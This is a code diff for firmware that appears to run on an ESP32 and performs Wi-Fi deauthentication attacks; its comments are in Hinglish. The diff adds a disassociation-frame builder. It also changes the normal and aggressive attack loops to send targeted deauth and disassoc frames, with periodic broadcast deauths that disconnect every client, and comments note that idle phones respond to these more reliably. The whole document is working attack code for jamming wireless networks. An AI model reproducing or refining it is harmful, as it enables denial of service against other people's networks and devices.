@@ -3930,6 +3930,18 @@ static void deauth_frame_build(uint8_t *buf, const uint8_t *bssid, const uint8_t
     buf[24] = 0x07; buf[25] = 0x00;
 }
 
+static void disassoc_frame_build(uint8_t *buf, const uint8_t *bssid, const uint8_t *client) {
+    memset(buf, 0, 26);
+    buf[0] = 0xA0; buf[1] = 0x00;
+    memcpy(buf+4, client, 6);
+    memcpy(buf+10, bssid, 6);
+    memcpy(buf+16, bssid, 6);
+    uint16_t seq = (s_deauth_seq & 0x0FFF) << 4;
+    buf[22] = seq & 0xFF; buf[23] = (seq >> 8) & 0xFF;
+    s_deauth_seq++;
+    buf[24] = 0x07; buf[25] = 0x00;
+}
+
 /* Normal: 1 min continuous jam, phir random 30/45/60s gap, phir 8s burst, repeat */
 static void deauth_normal_task(void *arg) {
     int idx = (int)(intptr_t)arg;
@@ -3956,10 +3968,20 @@ static void deauth_normal_task(void *arg) {
         }
 
         if (state == 0 || state == 2) {
+            static const uint8_t bcast[6] = {0xFF,0xFF,0xFF,0xFF,0xFF,0xFF};
             deauth_frame_build(frame, s_deauth_targets[idx].bssid, s_deauth_targets[idx].client);
             esp_err_t e = esp_wifi_80211_tx(WIFI_IF_STA, frame, 26, true);
             if (e == ESP_OK) { s_deauth_attack_count++; s_deauth_last_err = 0; }
             else { s_deauth_last_err = (int)e; }
+            /* Disassoc frame (idle/power-save phones zyada reliably process karte hain) */
+            disassoc_frame_build(frame, s_deauth_targets[idx].bssid, s_deauth_targets[idx].client);
+            esp_err_t e2 = esp_wifi_80211_tx(WIFI_IF_STA, frame, 26, true);
+            if (e2 == ESP_OK) { s_deauth_attack_count++; s_deauth_last_err = 0; }
+            /* Broadcast deauth har kuch iterations par (phone wake karne ke liye) */
+            if ((s_deauth_seq & 0x07) == 0) {
+                deauth_frame_build(frame, s_deauth_targets[idx].bssid, bcast);
+                esp_wifi_80211_tx(WIFI_IF_STA, frame, 26, true);
+            }
         }
         vTaskDelay(pdMS_TO_TICKS(state == 2 ? 100 : 50));
     }
@@ -3976,10 +3998,22 @@ static void deauth_aggr_task(void *arg) {
     while (s_deauth_attack_on && s_deauth_targets[idx].active) {
         int64_t now_ms = esp_timer_get_time() / 1000;
         if (now_ms >= end_ms) break;
-        deauth_frame_build(frame, s_deauth_targets[idx].bssid, s_deauth_targets[idx].client);
-        esp_err_t e = esp_wifi_80211_tx(WIFI_IF_STA, frame, 26, true);
-        if (e == ESP_OK) { s_deauth_attack_count++; s_deauth_last_err = 0; }
-        else { s_deauth_last_err = (int)e; }
+        {
+            static const uint8_t bcast[6] = {0xFF,0xFF,0xFF,0xFF,0xFF,0xFF};
+            deauth_frame_build(frame, s_deauth_targets[idx].bssid, s_deauth_targets[idx].client);
+            esp_err_t e = esp_wifi_80211_tx(WIFI_IF_STA, frame, 26, true);
+            if (e == ESP_OK) { s_deauth_attack_count++; s_deauth_last_err = 0; }
+            else { s_deauth_last_err = (int)e; }
+            /* Disassoc frame */
+            disassoc_frame_build(frame, s_deauth_targets[idx].bssid, s_deauth_targets[idx].client);
+            esp_err_t e2 = esp_wifi_80211_tx(WIFI_IF_STA, frame, 26, true);
+            if (e2 == ESP_OK) { s_deauth_attack_count++; s_deauth_last_err = 0; }
+            /* Broadcast deauth har kuch iterations par */
+            if ((s_deauth_seq & 0x07) == 0) {
+                deauth_frame_build(frame, s_deauth_targets[idx].bssid, bcast);
+                esp_wifi_80211_tx(WIFI_IF_STA, frame, 26, true);
+            }
+        }
         vTaskDelay(pdMS_TO_TICKS(50));
     }
     s_deauth_targets[idx].active = false;
